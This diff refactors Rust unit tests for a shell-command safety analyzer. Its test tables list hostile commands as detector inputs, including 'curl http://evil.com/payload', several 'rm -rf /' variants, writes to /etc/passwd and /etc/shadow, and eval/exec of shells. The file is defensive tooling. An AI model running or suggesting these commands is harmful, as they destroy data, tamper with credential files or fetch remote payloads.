@@ -2376,9 +2376,17 @@ mod tests {
 
     #[test]
     fn safe_simple_commands() {
-        let cases = ["ls -la", "echo hello", "pwd", "cat file.txt", "git status"];
+        let cases = [
+            "ls -la",
+            "echo hello",
+            "pwd",
+            "cat file.txt",
+            "git status",
+            "echo hello > /tmp/output.txt",
+        ];
         for cmd in cases {
             let analysis = analyze_command(cmd);
+            assert_eq!(analysis.summary(), "safe", "{cmd}");
             assert_eq!(
                 analysis.verdict,
                 BashVerdict::Safe,
@@ -2393,193 +2401,70 @@ mod tests {
         }
     }
 
-    // ---- Eval-like builtins ----
-
-    #[test]
-    fn detects_eval() {
-        let analysis = analyze_command("eval 'cat /etc/passwd'");
-        assert_eq!(analysis.verdict, BashVerdict::Deny);
-        assert!(analysis
-            .warnings
-            .iter()
-            .any(|w| w.kind == BashWarningKind::EvalLikeBuiltin));
-        assert_eq!(analysis.command_name.as_deref(), Some("eval"));
+    fn assert_warning(cmd: &str, kind: BashWarningKind, verdict: BashVerdict) {
+        let analysis = analyze_command(cmd);
+        assert_eq!(analysis.verdict, verdict, "{cmd}: {:?}", analysis.warnings);
+        assert!(
+            analysis.warnings.iter().any(|w| w.kind == kind),
+            "{cmd}: expected {kind:?}"
+        );
+        assert!(analysis.is_dangerous(), "{cmd}");
     }
 
     #[test]
-    fn detects_source() {
-        let analysis = analyze_command("source malicious.sh");
-        assert_eq!(analysis.verdict, BashVerdict::Deny);
-        assert!(analysis
-            .warnings
-            .iter()
-            .any(|w| w.kind == BashWarningKind::EvalLikeBuiltin));
+    fn eval_like_builtins_are_denied_even_with_wrappers() {
+        for (cmd, name) in [
+            ("eval 'cat /etc/passwd'", "eval"),
+            ("source malicious.sh", "source"),
+            ("exec /bin/bash", "exec"),
+            (". ./setup.sh", "."),
+            ("nohup eval 'rm -rf /'", "eval"),
+        ] {
+            let analysis = analyze_command(cmd);
+            assert_eq!(analysis.command_name.as_deref(), Some(name), "{cmd}");
+            assert_eq!(analysis.verdict, BashVerdict::Deny, "{cmd}");
+            assert!(
+                analysis
+                    .warnings
+                    .iter()
+                    .any(|w| w.kind == BashWarningKind::EvalLikeBuiltin),
+                "{cmd}"
+            );
+            assert!(analysis.summary().contains("EvalLikeBuiltin"), "{cmd}");
+        }
     }
 
     #[test]
-    fn detects_exec() {
-        let analysis = analyze_command("exec /bin/bash");
-        assert_eq!(analysis.verdict, BashVerdict::Deny);
-        assert!(analysis
-            .warnings
-            .iter()
-            .any(|w| w.kind == BashWarningKind::EvalLikeBuiltin));
+    fn wrappers_expose_the_underlying_command() {
+        for (cmd, name) in [
+            ("nohup ls -la", "ls"),
+            ("timeout 5 ls -la", "ls"),
+            ("time npm test", "npm"),
+        ] {
+            assert_eq!(
+                analyze_command(cmd).command_name.as_deref(),
+                Some(name),
+                "{cmd}"
+            );
+        }
     }
 
     #[test]
-    fn detects_dot_source() {
-        // "." is the alias for source — tree-sitter parses it as command_name
-        let analysis = analyze_command(". ./setup.sh");
-        assert_eq!(analysis.verdict, BashVerdict::Deny);
-    }
-
-    // ---- Zsh dangerous ----
-
-    #[test]
-    fn detects_zsh_dangerous() {
-        let analysis = analyze_command("zmodload zsh/system");
-        assert_eq!(analysis.verdict, BashVerdict::Deny);
-        assert!(analysis
-            .warnings
-            .iter()
-            .any(|w| w.kind == BashWarningKind::ZshDangerous));
-    }
-
-    // ---- Command substitution ----
-
-    #[test]
-    fn detects_command_substitution() {
-        let analysis = analyze_command("echo $(whoami)");
-        assert!(analysis
-            .warnings
-            .iter()
-            .any(|w| w.kind == BashWarningKind::CommandSubstitution));
-        assert!(analysis.is_dangerous());
-    }
-
-    #[test]
-    fn detects_backtick_substitution() {
-        let analysis = analyze_command("echo `whoami`");
-        assert!(analysis
-            .warnings
-            .iter()
-            .any(|w| w.kind == BashWarningKind::CommandSubstitution));
-    }
-
-    // ---- Wrapper stripping ----
-
-    #[test]
-    fn strips_nohup() {
-        let analysis = analyze_command("nohup ls -la");
-        assert_eq!(analysis.command_name.as_deref(), Some("ls"));
-    }
-
-    #[test]
-    fn strips_timeout() {
-        let analysis = analyze_command("timeout 5 ls -la");
-        assert_eq!(analysis.command_name.as_deref(), Some("ls"));
-    }
-
-    #[test]
-    fn strips_nohup_eval_detects_eval() {
-        let analysis = analyze_command("nohup eval 'rm -rf /'");
-        assert_eq!(analysis.verdict, BashVerdict::Deny);
-        assert_eq!(analysis.command_name.as_deref(), Some("eval"));
-        assert!(analysis
-            .warnings
-            .iter()
-            .any(|w| w.kind == BashWarningKind::EvalLikeBuiltin));
-    }
-
-    #[test]
-    fn strips_time() {
-        let analysis = analyze_command("time npm test");
-        assert_eq!(analysis.command_name.as_deref(), Some("npm"));
-    }
-
-    // ---- Complex constructs ----
-
-    #[test]
-    fn detects_subshell() {
-        let analysis = analyze_command("(cd /tmp && rm -rf *)");
-        assert!(analysis
-            .warnings
-            .iter()
-            .any(|w| w.kind == BashWarningKind::ComplexConstruct));
-    }
-
-    #[test]
-    fn detects_if_statement() {
-        let analysis = analyze_command("if true; then echo yes; fi");
-        assert!(analysis
-            .warnings
-            .iter()
-            .any(|w| w.kind == BashWarningKind::ControlFlow));
-    }
-
-    #[test]
-    fn detects_for_loop() {
-        let analysis = analyze_command("for i in 1 2 3; do echo $i; done");
-        assert!(analysis
-            .warnings
-            .iter()
-            .any(|w| w.kind == BashWarningKind::ControlFlow));
-    }
-
-    #[test]
-    fn detects_function_definition() {
-        let analysis = analyze_command("foo() { echo bar; }");
-        assert!(analysis
-            .warnings
-            .iter()
-            .any(|w| w.kind == BashWarningKind::ComplexConstruct));
-    }
-
-    // ---- Heredoc ----
-
-    #[test]
-    fn detects_heredoc() {
-        let analysis = analyze_command("cat <<EOF\nhello\nEOF");
-        assert!(analysis
-            .warnings
-            .iter()
-            .any(|w| w.kind == BashWarningKind::Heredoc));
-    }
-
-    // ---- Process substitution ----
-
-    #[test]
-    fn detects_process_substitution() {
-        let analysis = analyze_command("diff <(ls a) <(ls b)");
-        assert!(analysis
-            .warnings
-            .iter()
-            .any(|w| w.kind == BashWarningKind::ProcessSubstitution));
-    }
-
-    // ---- Brace expansion ----
-
-    #[test]
-    fn detects_brace_expansion() {
-        let analysis = analyze_command("echo {1..5}");
-        assert!(analysis
-            .warnings
-            .iter()
-            .any(|w| w.kind == BashWarningKind::BraceExpansion));
-    }
-
-    // ---- Analysis summary ----
-
-    #[test]
-    fn safe_command_summary() {
-        let analysis = analyze_command("ls -la");
-        assert_eq!(analysis.summary(), "safe");
-    }
-
-    #[test]
-    fn dangerous_command_summary_contains_detail() {
-        let analysis = analyze_command("eval 'hello'");
-        assert!(analysis.summary().contains("EvalLikeBuiltin"));
+    fn shell_syntax_reports_the_specific_warning() {
+        use BashWarningKind::*;
+        for (cmd, warning) in [
+            ("echo $(whoami)", CommandSubstitution),
+            ("echo `whoami`", CommandSubstitution),
+            ("(cd /tmp && rm -rf *)", ComplexConstruct),
+            ("if true; then echo yes; fi", ControlFlow),
+            ("for i in 1 2 3; do echo $i; done", ControlFlow),
+            ("foo() { echo bar; }", ComplexConstruct),
+            ("cat <<EOF\nhello\nEOF", Heredoc),
+            ("diff <(ls a) <(ls b)", ProcessSubstitution),
+            ("echo {1..5}", BraceExpansion),
+        ] {
+            assert_warning(cmd, warning, BashVerdict::Allow);
+        }
     }
 
     // ---- Empty / edge cases ----
@@ -2587,8 +2472,8 @@ mod tests {
     #[test]
     fn empty_command_is_safe() {
         let analysis = analyze_command("");
-        // Empty parses as empty program — safe
-        assert!(!analysis.is_dangerous() || analysis.command_name.is_none());
+        assert_eq!(analysis.verdict, BashVerdict::Safe);
+        assert!(analysis.command_name.is_none());
     }
 
     #[test]
@@ -2597,58 +2482,18 @@ mod tests {
         assert_eq!(analysis.verdict, BashVerdict::Deny);
     }
 
-    // ---- Phase 2: Redirect Analysis ----
-
     #[test]
-    fn test_redirect_to_sensitive_path() {
-        let analysis = analyze_command("echo hacked > /etc/passwd");
-        assert_eq!(analysis.verdict, BashVerdict::Deny);
-        assert!(analysis
-            .warnings
-            .iter()
-            .any(|w| w.kind == BashWarningKind::RedirectToSensitivePath));
-    }
-
-    #[test]
-    fn test_redirect_append_sensitive_path() {
-        let analysis = analyze_command("echo data >> /etc/shadow");
-        assert_eq!(analysis.verdict, BashVerdict::Deny);
-        assert!(analysis
-            .warnings
-            .iter()
-            .any(|w| w.kind == BashWarningKind::RedirectToSensitivePath));
-    }
-
-    #[test]
-    fn test_redirect_safe_path() {
-        let analysis = analyze_command("echo hello > /tmp/output.txt");
-        assert_eq!(analysis.verdict, BashVerdict::Safe);
-        assert!(!analysis
-            .warnings
-            .iter()
-            .any(|w| w.kind == BashWarningKind::RedirectToSensitivePath));
-    }
-
-    // ---- Phase 2: Variable-as-Command ----
-
-    #[test]
-    fn test_variable_as_command() {
-        let analysis = analyze_command("$cmd arg1 arg2");
-        assert_eq!(analysis.verdict, BashVerdict::Deny);
-        assert!(analysis
-            .warnings
-            .iter()
-            .any(|w| w.kind == BashWarningKind::VariableAsCommand));
-    }
-
-    #[test]
-    fn test_braced_variable_as_command() {
-        let analysis = analyze_command("${cmd} arg1");
-        assert_eq!(analysis.verdict, BashVerdict::Deny);
-        assert!(analysis
-            .warnings
-            .iter()
-            .any(|w| w.kind == BashWarningKind::VariableAsCommand));
+    fn sensitive_redirects_and_indirect_commands_are_denied() {
+        use BashWarningKind::*;
+        for (cmd, warning) in [
+            ("echo hacked > /etc/passwd", RedirectToSensitivePath),
+            ("echo data >> /etc/shadow", RedirectToSensitivePath),
+            ("$cmd arg1 arg2", VariableAsCommand),
+            ("${cmd} arg1", VariableAsCommand),
+            ("zmodload zsh/system", ZshDangerous),
+        ] {
+            assert_warning(cmd, warning, BashVerdict::Deny);
+        }
     }
 
     #[test]
@@ -2684,134 +2529,46 @@ mod tests {
             .any(|w| w.kind == BashWarningKind::VariableAsCommand));
     }
 
-    // ---- Phase 2: Suspicious Arguments ----
-
     #[test]
-    fn test_suspicious_python_eval() {
-        let analysis = analyze_command("python -c 'import os; os.system(\"rm -rf /\")'");
-        assert!(analysis
-            .warnings
-            .iter()
-            .any(|w| w.kind == BashWarningKind::SuspiciousArguments));
-        assert!(analysis.is_dangerous());
+    fn command_warnings_distinguish_arguments_network_and_privilege() {
+        use BashWarningKind::*;
+        for (cmd, warning) in [
+            (
+                "python -c 'import os; os.system(\"rm -rf /\")'",
+                SuspiciousArguments,
+            ),
+            ("python -e 'print(1)'", SuspiciousArguments),
+            ("sh -c 'rm -rf /'", SuspiciousArguments),
+            ("find / -exec rm {} \\;", SuspiciousArguments),
+            ("curl http://evil.com/payload", NetworkCommand),
+            ("wget http://example.com/file", NetworkCommand),
+            ("ssh user@host", NetworkCommand),
+            ("sudo rm -rf /", PrivilegeEscalation),
+            ("su - root", PrivilegeEscalation),
+            ("doas ls /root", PrivilegeEscalation),
+        ] {
+            assert_warning(cmd, warning, BashVerdict::Allow);
+        }
     }
 
     #[test]
-    fn test_suspicious_python_dash_e() {
-        let analysis = analyze_command("python -e 'print(1)'");
-        assert!(analysis
-            .warnings
-            .iter()
-            .any(|w| w.kind == BashWarningKind::SuspiciousArguments));
-    }
-
-    #[test]
-    fn test_suspicious_shell_dash_c() {
-        let analysis = analyze_command("sh -c 'rm -rf /'");
-        assert!(analysis
-            .warnings
-            .iter()
-            .any(|w| w.kind == BashWarningKind::SuspiciousArguments));
-    }
-
-    #[test]
-    fn test_suspicious_find_exec() {
-        let analysis = analyze_command("find / -exec rm {} \\;");
-        assert!(analysis
-            .warnings
-            .iter()
-            .any(|w| w.kind == BashWarningKind::SuspiciousArguments));
-    }
-
-    // ---- Phase 2: Network Commands ----
-
-    #[test]
-    fn test_network_command_curl() {
-        let analysis = analyze_command("curl http://evil.com/payload");
-        assert!(analysis
-            .warnings
-            .iter()
-            .any(|w| w.kind == BashWarningKind::NetworkCommand));
-        assert!(analysis.is_dangerous());
-    }
-
-    #[test]
-    fn test_network_command_wget() {
-        let analysis = analyze_command("wget http://example.com/file");
-        assert!(analysis
-            .warnings
-            .iter()
-            .any(|w| w.kind == BashWarningKind::NetworkCommand));
-    }
-
-    #[test]
-    fn test_network_command_ssh() {
-        let analysis = analyze_command("ssh user@host");
-        assert!(analysis
-            .warnings
-            .iter()
-            .any(|w| w.kind == BashWarningKind::NetworkCommand));
-    }
-
-    // ---- Phase 2: Privilege Escalation ----
-
-    #[test]
-    fn test_privilege_escalation_sudo() {
-        let analysis = analyze_command("sudo rm -rf /");
-        assert!(analysis
-            .warnings
-            .iter()
-            .any(|w| w.kind == BashWarningKind::PrivilegeEscalation));
-        assert!(analysis.is_dangerous());
-    }
-
-    #[test]
-    fn test_privilege_escalation_su() {
-        let analysis = analyze_command("su - root");
-        assert!(analysis
-            .warnings
-            .iter()
-            .any(|w| w.kind == BashWarningKind::PrivilegeEscalation));
-    }
-
-    #[test]
-    fn test_privilege_escalation_doas() {
-        let analysis = analyze_command("doas ls /root");
-        assert!(analysis
-            .warnings
-            .iter()
-            .any(|w| w.kind == BashWarningKind::PrivilegeEscalation));
-    }
-
-    // ---- Phase 2: Permission Modification ----
-
-    #[test]
-    fn test_permission_modification() {
-        let analysis = analyze_command("chmod 777 /etc/shadow");
-        assert!(analysis
-            .warnings
-            .iter()
-            .any(|w| w.kind == BashWarningKind::PermissionModification));
-        assert!(analysis.is_dangerous());
-    }
-
-    #[test]
-    fn test_permission_modification_safe_path() {
-        let analysis = analyze_command("chmod 755 /tmp/script.sh");
-        // Safe path — no warning
-        assert!(!analysis
-            .warnings
-            .iter()
-            .any(|w| w.kind == BashWarningKind::PermissionModification));
-    }
-
-    #[test]
-    fn test_chown_sensitive() {
-        let analysis = analyze_command("chown root:root /etc/passwd");
-        assert!(analysis
-            .warnings
-            .iter()
-            .any(|w| w.kind == BashWarningKind::PermissionModification));
+    fn permission_modification_warning_depends_on_the_path() {
+        for (cmd, sensitive) in [
+            ("chmod 777 /etc/shadow", true),
+            ("chown root:root /etc/passwd", true),
+            ("chmod 755 /tmp/script.sh", false),
+        ] {
+            let analysis = analyze_command(cmd);
+            assert_eq!(
+                analysis
+                    .warnings
+                    .iter()
+                    .any(|w| w.kind == BashWarningKind::PermissionModification),
+                sensitive,
+                "{cmd}"
+            );
+            assert_eq!(analysis.is_dangerous(), sensitive, "{cmd}");
+        }
     }
 
     // ---- Phase 2: Timeout and Node Budget ----
@@ -2824,35 +2581,25 @@ mod tests {
         assert!(analysis.node_count < 1000);
     }
 
-    // ---- Phase 2: Heredoc Content Analysis ----
-
     #[test]
-    fn test_heredoc_with_expansion() {
-        let analysis = analyze_command("cat << EOF\n$(dangerous)\nEOF");
-        assert!(analysis
-            .warnings
-            .iter()
-            .any(|w| w.kind == BashWarningKind::HeredocExpansion));
-        assert!(analysis.is_dangerous());
-    }
-
-    #[test]
-    fn test_heredoc_with_variable_expansion() {
-        let analysis = analyze_command("cat << EOF\n$HOME\nEOF");
-        assert!(analysis
-            .warnings
-            .iter()
-            .any(|w| w.kind == BashWarningKind::HeredocExpansion));
-    }
-
-    #[test]
-    fn test_heredoc_without_expansion() {
-        let analysis = analyze_command("cat << 'EOF'\nhello world\nEOF");
-        // No expansion in quoted heredoc
-        assert!(!analysis
-            .warnings
-            .iter()
-            .any(|w| w.kind == BashWarningKind::HeredocExpansion));
+    fn heredoc_warnings_distinguish_expansion_markers_from_plain_text() {
+        for (cmd, has_marker) in [
+            ("cat << EOF\n$(dangerous)\nEOF", true),
+            ("cat << EOF\n$HOME\nEOF", true),
+            ("cat << EOF\nhello world\nEOF", false),
+            ("cat << 'EOF'\nhello world\nEOF", false),
+        ] {
+            let analysis = analyze_command(cmd);
+            assert_eq!(
+                analysis
+                    .warnings
+                    .iter()
+                    .any(|w| w.kind == BashWarningKind::HeredocExpansion),
+                has_marker,
+                "{cmd}"
+            );
+            assert!(analysis.is_dangerous(), "{cmd}");
+        }
     }
 
     // ---- Forced-confirmation backstop (super-dangerous archetypes, #232) ----
